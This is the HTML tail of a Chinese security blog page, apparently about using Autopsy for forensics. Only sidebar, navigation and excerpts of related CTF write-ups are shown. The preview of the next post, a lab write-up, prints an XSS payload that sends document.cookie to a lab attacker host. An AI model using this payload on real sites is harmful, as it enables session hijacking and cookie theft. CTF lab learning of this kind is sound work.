src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/31.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post"><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">HTB-Imagery-WP</div></div><div class="info-2"><div class="info-item-1">HTB-Imagery扫描靶机 1nmap -A -v 10.10.11.88   就两个端口，有个8000端口可以访问，把imagery.htb放到host然后访问一下  进入后可以看到右上角个注册和登录按钮，先注册然后登陆进去   有个upload按钮，可以上传图片格式的文件，先尝试上传图片  在自己的图库里面可以看到刚刚上传的图片，并且可以下载删除，但是不能传送和修改图片，估计需要admin账号，查看一下登陆框有没有xss漏洞  看来啥也没有，看一下页面，可以发现最底下有个有个Report bug的按钮  这个是用来报告图库的bug使用  测试一下有没有xss漏洞，用bp抓包，可以看到有返回请求，不断的发请求  利用xss漏洞拿到admin的cookie 1&lt;img src=1 onerror=&quot;document.location=&#x27;http://10.10.14.24/cxk/&#x27;+ document.cookie&quot;&gt;&lt;/img&gt;  成功的拿到了admin的cookie，然后将cookie写到后台，更新重新打开...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2025/05/17/%E7%AC%AC%E4%BA%8C%E5%B1%8A%E2%80%9CParloo%E2%80%9DCTF%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94%E6%8C%91%E6%88%98%E8%B5%9B-%E5%AD%A6%E7%94%9F%E7%BB%84%EF%BC%88CTF%EF%BC%89/" title="第二届“Parloo”CTF应急响应挑战赛-学生组（CTF）"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/33.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-05-17</div><div class="info-item-2">第二届“Parloo”CTF应急响应挑战赛-学生组（CTF）</div></div><div class="info-2"><div class="info-item-1"> title: 第二届Parloo杯CTF应急响应挑战赛date: 2025-05-18 13:23:32categories:  网络安全tags:  ctf  网络安全  应急响应  密码学  python banner_img: &#x2F;img&#x2F;df0fd0ee5e9bd441452f544d6a3b6250.png banner_img_height: 84 banner_mask_alpha: 0.3  Crypto循环锁链12311 0D 19 0E 12 2A 74 42 31 2B 25 00 07 0C 16 3927 21 03 00 28 0D 27 20 26 2C 19 00 0C 3B 04 3922 19 52 44 0D  还原思路简述 加密逻辑猜测 题面提示“每个字节被锁在一个无尽的循环中”，很像典型的环形 XOR： 1c[i] = p[i] ⊕ p[(i+1) mod N]          (0 ≤ i &lt; N)  其中 p 为明文，c 为给出的 37 字节密文。  利用已知前缀定位“起点” 已知 flag 以  1pal...</div></div></div></a><a class="pagination-related" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/36.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-09-14</div><div class="info-item-2">古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值</div></div><div class="info-2"><div class="info-item-1">他们是国内最后一批完整亲历“古法CTF”时代的从业者。在大模型尚未深度介入竞赛赛场的阶段，CTF的胜利依靠人类的逻辑推演、反复调试的指尖实践，以及无数个漫漫长夜里，调试至临界点迸发的思维顿悟。当AI大规模改写竞赛范式之后，这一代人的成长轨迹，也成为网络安全竞赛发展史上一道清晰的时代界碑。 1. 黄金时代：键盘上的安全匠人在圈内，“古法CTF”这个带着几分戏谑的称呼，指的是一种以人工分析、底层原理和手工利用为核心的竞赛范式。彼时没有生成式AI辅助解题，不存在大模型一键批量生成exploit、脚本与Payload。面对捕获的流量样本、编译后的二进制程序、经过多重变换的密文，选手所有突破，都必须建立在自身知识储备之上。 一场典型的古法CTF竞赛，充满大量手工化、底层化的分析工作。以USB HID键盘流量为例，选手需要先理解HID报告描述符与中断传输机制：标准键盘报告通常包含修饰键字节和若干按键Usage ID字节。若看到0x04，它对应的是字母a，而非左Alt；左Alt通常出现在修饰键字节的bit2，或对应Usage ID 0xE2；0x59则代表小键盘数字1。只有结合HID Usag...</div></div></div></a><a class="pagination-related" href="/2025/12/29/%E7%AC%AC%E5%8D%81%E4%B9%9D%E5%B1%8A%E5%85%A8%E5%9B%BD%E5%A4%A7%E5%AD%A6%E7%94%9F%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8%E7%AB%9E%E8%B5%9B%E6%9A%A8%E7%AC%AC%E4%B8%89%E5%B1%8A-%E2%80%9C%E9%95%BF%E5%9F%8E%E6%9D%AF%E2%80%9D%E7%BD%91%E6%95%B0%E6%99%BA%E5%AE%89%E5%85%A8%E5%A4%A7%E8%B5%9B%E5%88%9D%E8%B5%9BWP/" title="第十九届全国大学生信息安全竞赛暨第三届 “长城杯”网数智安全大赛初赛WP"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/32.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-12-29</div><div class="info-item-2">第十九届全国大学生信息安全竞赛暨第三届 “长城杯”网数智安全大赛初赛WP</div></div><div class="info-2"><div class="info-item-1">                  </div></div></div></a><a class="pagination-related" href="/2025/05/07/WAF%E7%9A%84%E5%B8%B8%E8%A7%81%E7%BB%95%E8%BF%87%E6%96%B9%E6%B3%95/" title="WAF的常见绕过方法"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/34.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-05-07</div><div class="info-item-2">WAF的常见绕过方法</div></div><div class="info-2"><div class="info-item-1">1这个是网上看到的二向箔WAF资料，感觉挺好的，借鉴一下                   </div></div></div></a><a class="pagination-related" href="/2026/01/20/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90%E5%92%8CWindows%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94%E7%9A%84%E9%83%A8%E5%88%86%E5%8E%9F%E5%88%9B%E9%A2%98/" title="流量分析和Windows应急响应的部分原创题(含附件)"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/55.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-01-20</div><div class="info-item-2">流量分析和Windows应急响应的部分原创题(含附件)</div></div><div class="info-2"><div class="info-item-1">1.misc，先给一个压缩包伪装加密，然后提供一个图片，图片使用zsteg隐写提示文件分离的压缩包解压密码，然后解压出doro.doc，rodo.doc中藏一个图片，图片下方放入flag 解压密码：GIF_LSB_Ezflag 最终flag{Ctts_get_the_flag!!} 2.使用Windows搭建一个网站，进行应急响应 开机密码：xiaochen112233 2.流量分析应急响应—流量分析 1.hack的IP地址作为flag提交 flag{192.168.20.137} 2.hack访问的端口有哪些？从小到大排序提交，flag{xx,xx,xx,xx} flag{80,433} 3,hack找到的第一个可注入网页名称是什么？ flag{shell.php} 4.hack上传的木马文件名称是什么？ flag{1233.php} 5.hack的木马key是什么？ flag{cmd} 6.靶机的系统版本是多少？hint:只需要写版本号即可 flag{6.1.7601} 7.hack执行的第一个命令是什么？ flag{dir} 8.hack获取的开机密码是多少？ flag{x...</div></div></div></a><a class="pagination-related" href="/2026/02/06/%E4%B8%93%E4%B8%9A%E7%BD%91%E5%9D%80%E7%9B%AE%E5%BD%95%E6%89%AB%E6%8F%8F%E5%B7%A5%E5%85%B7%E7%94%A8%E6%88%B7%E6%89%8B%E5%86%8C/" title="专业网址目录扫描工具用户手册"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-02-06</div><div class="info-item-2">专业网址目录扫描工具用户手册</div></div><div class="info-2"><div class="info-item-1">项目地址：https://github.com/benbenbendang/WebScan-Pro WebScan Pro - 专业网址目录扫描工具用户手册1. 工具概述与价值主张WebScan Pro 是一款专为安全研究人员和渗透测试工程师设计的高性能网站目录扫描工具。它采用模块化架构设计，结合了强大的多线程扫描引擎与直观的图形用户界面（GUI），旨在帮助用户快速、准确地发现目标网站的隐藏资源、未授权访问接口及敏感文件。  核心价值 高效发现：基于连接池技术的多线程并发扫描，大幅提升扫描速度。 灵活易用：同时提供专业的命令行（CLI）模式和现代化的图形界面（GUI），满足不同场景需求。 智能监控：实时可视化展示扫描进度、状态码分布及网络响应情况。 国际化支持：内置中英文双语界面，一键切换，打破语言障碍。   2. 系统要求与安装部署步骤2.1 系统环境要求 操作系统：Windows 10&#x2F;11, macOS, Linux (Ubuntu&#x2F;CentOS等) 运行环境：Python 3.6 及以上版本 依赖库：PyQt6, requests, rich, col...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/butterfly-icon.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Benben Dan</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">35</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">37</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">4</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/benbenbendang"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/benbenbendang" target="_blank" title="Github"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">愿诸位道友心境四季如春❤</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#Autopsy%E7%9A%84%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95"><span class="toc-number">1.</span> <span class="toc-text">Autopsy的使用方法</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#kali%E4%B8%AD%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95"><span class="toc-number">1.1.</span> <span class="toc-text">kali中使用方法</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-%E6%A0%B8%E5%BF%83%E8%AE%BE%E7%BD%AE%E9%A1%B9"><span class="toc-number">1.1.1.</span> <span class="toc-text">1. 核心设置项</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-%E6%97%B6%E9%97%B4%E4%B8%8E%E5%90%8C%E6%AD%A5%E8%AE%BE%E7%BD%AE%EF%BC%88%E5%AF%B9%E5%8F%96%E8%AF%81%E9%9D%9E%E5%B8%B8%E9%87%8D%E8%A6%81%EF%BC%89"><span class="toc-number">1.1.2.</span> <span class="toc-text">2. 时间与同步设置（对取证非常重要）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-%E8%BF%9B%E9%98%B6%E6%95%B0%E6%8D%AE%E5%BA%93%EF%BC%88%E5%81%9A-CTF-%E6%88%96%E5%B8%B8%E8%A7%84%E5%8F%96%E8%AF%81%E5%8F%AF%E9%80%89%EF%BC%89"><span class="toc-number">1.1.3.</span> <span class="toc-text">3. 进阶数据库（做 CTF 或常规取证可选）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%96%91%E9%9A%BE%E8%A7%A3%E6%83%91%EF%BC%88Linux%EF%BC%89"><span class="toc-number">1.1.4.</span> <span class="toc-text">疑难解惑（Linux）</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%82%B9%E5%87%BBAnalyze%E9%87%8C%E9%9D%A2%E6%B2%A1%E6%9C%89%E6%96%87%E4%BB%B6%E6%83%85%E5%86%B5"><span class="toc-number">1.1.4.1.</span> <span class="toc-text">点击Analyze里面没有文件情况</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E7%AC%AC%E4%B8%80%E6%AD%A5%EF%BC%9A%E5%9C%A8%E7%BB%88%E7%AB%AF%E6%89%BE%E5%88%B0%E7%9C%9F%E6%AD%A3%E7%9A%84%E5%88%86%E5%8C%BA%E8%B5%B7%E5%A7%8B%E4%BD%8D%E7%BD%AE"><span class="toc-number">1.1.4.1.1.</span> <span class="toc-text">第一步：在终端找到真正的分区起始位置</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#%E7%AC%AC%E4%BA%8C%E6%AD%A5%EF%BC%9A%E5%9C%A8-Autopsy-%E4%B8%AD%E9%87%8D%E6%96%B0%E6%B7%BB%E5%8A%A0%E8%AF%A5%E5%88%86%E5%8C%BA"><span class="toc-number">1.1.4.1.2.</span> <span class="toc-text">第二步：在 Autopsy 中重新添加该分区</span></a></li></ol></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Windows%E4%B8%AD%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95"><span class="toc-number">1.2.</span> <span class="toc-text">Windows中使用方法</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-Disk-Image-or-VM-File%EF%BC%88%E7%A3%81%E7%9B%98%E9%95%9C%E5%83%8F%E6%88%96%E8%99%9A%E6%8B%9F%E6%9C%BA%E6%96%87%E4%BB%B6%EF%BC%89"><span class="toc-number">1.2.1.</span> <span class="toc-text">1. Disk Image or VM File（磁盘镜像或虚拟机文件）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-Local-Disk%EF%BC%88%E6%9C%AC%E5%9C%B0%E7%A3%81%E7%9B%98%EF%BC%89"><span class="toc-number">1.2.2.</span> <span class="toc-text">2. Local Disk（本地磁盘）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-Logical-Files%EF%BC%88%E9%80%BB%E8%BE%91%E6%96%87%E4%BB%B6%EF%BC%89"><span class="toc-number">1.2.3.</span> <span class="toc-text">3. Logical Files（逻辑文件）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-Unallocated-Space-Image-File%EF%BC%88%E6%9C%AA%E5%88%86%E9%85%8D%E7%A9%BA%E9%97%B4%E9%95%9C%E5%83%8F%EF%BC%89"><span class="toc-number">1.2.4.</span> <span class="toc-text">4. Unallocated Space Image File（未分配空间镜像）</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%88%97%E9%A2%98"><span class="toc-number">2.</span> <span class="toc-text">列题</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - WinterMute-1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1">VulnHub靶机渗透 - WinterMute-1</a><time datetime="2026-10-24T09:50:00.000Z" title="发表于 2026-10-24 17:50:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/06.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - PowerGrid 1.0.1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1">VulnHub靶机渗透 - PowerGrid 1.0.1</a><time datetime="2026-10-24T09:41:00.000Z" title="发表于 2026-10-24 17:41:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/36.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"/></a><div class="content"><a class="title" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值">古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值</a><time datetime="2026-09-14T03:15:00.000Z" title="发表于 2026-09-14 11:15:00">2026-09-14</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/51.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="漏洞挖掘心得：从资产收集到报告提交"/></a><div class="content"><a class="title" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交">漏洞挖掘心得：从资产收集到报告提交</a><time datetime="2026-09-02T01:00:00.000Z" title="发表于 2026-09-02 09:00:00">2026-09-02</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/21.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="ENScan Aurora GUI图形化"/></a><div class="content"><a class="title" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化">ENScan Aurora GUI图形化</a><time datetime="2026-08-03T00:53:33.000Z" title="发表于 2026-08-03 08:53:33">2026-08-03</time></div></div></div></div></div></div></main><footer id="footer" style="background-image: url(/img/wallhaven-k881zd_2560x160.webp);"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2023 - 2026 By Benben Dan</span></div><div class="footer_custom_text">Hi!欢迎来到我的博客网站</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.3"></script><script src="/js/main.js?v=5.5.3"></script><script src="https://cdn.jsdelivr.net/npm/vanilla-lazyload@19.1.3/dist/lazyload.iife.min.js"></script><script src="/js/snackbar.min.js"></script><div class="js-pjax"></div><div id="aplayer-fixed"></div><script src="/js/local-music.js?v=20260826-manual-play"></script><script defer="defer" id="fluttering_ribbon" mobile="true" src="/js/canvas-fluttering-ribbon.min.js"></script><script id="click-heart" src="/js/click-heart.min.js" async="async" mobile="false"></script><script src="/js/pjax.min.js" defer="defer"></script><script>document.addEventListener('DOMContentLoaded', () => {
+  const pjaxSelectors = ["head > title","#config-diff","#body-wrap","#rightside-config-hide","#rightside-config-show",".js-pjax"]
+
+  window.pjax = new Pjax({
+    elements: 'a:not([target="_blank"])',
+    selectors: pjaxSelectors,
+    cacheBust: false,
+    analytics: false,
+    scrollRestoration: false
+  })
+
+  const triggerPjaxFn = (val) => {
+    if (!val) return
+    Object.values(val).forEach(fn => {
+      try {
+        fn()
+      } catch (err) {
+        console.debug('Pjax callback failed:', err)
+      }
+    })
+  }
+
+  document.addEventListener('pjax:send', () => {
+    // removeEventListener
+    btf.removeGlobalFnEvent('pjaxSendOnce')
+    btf.removeGlobalFnEvent('themeChange')
+
+    // reset readmode
+    const $bodyClassList = document.body.classList
+    if ($bodyClassList.contains('read-mode')) $bodyClassList.remove('read-mode')
+
+    triggerPjaxFn(window.globalFn.pjaxSend)
+  })
+
+  document.addEventListener('pjax:complete', () => {
+    btf.removeGlobalFnEvent('pjaxCompleteOnce')
+    document.querySelectorAll('script[data-pjax]').forEach(item => {
+      const newScript = document.createElement('script')
+      const content = item.text || item.textContent || item.innerHTML || ""
+      Array.from(item.attributes).forEach(attr => newScript.setAttribute(attr.name, attr.value))
+      newScript.appendChild(document.createTextNode(content))
+      item.parentNode.replaceChild(newScript, item)
+    })
+
+    triggerPjaxFn(window.globalFn.pjaxComplete)
+  })
+
+  document.addEventListener('pjax:error', e => {
+    if (e.request.status === 404) {
+      false
+        ? pjax.loadUrl('/404.html')
+        : window.location.href = e.request.responseURL
+    }
+  })
+})</script></div></body></html>
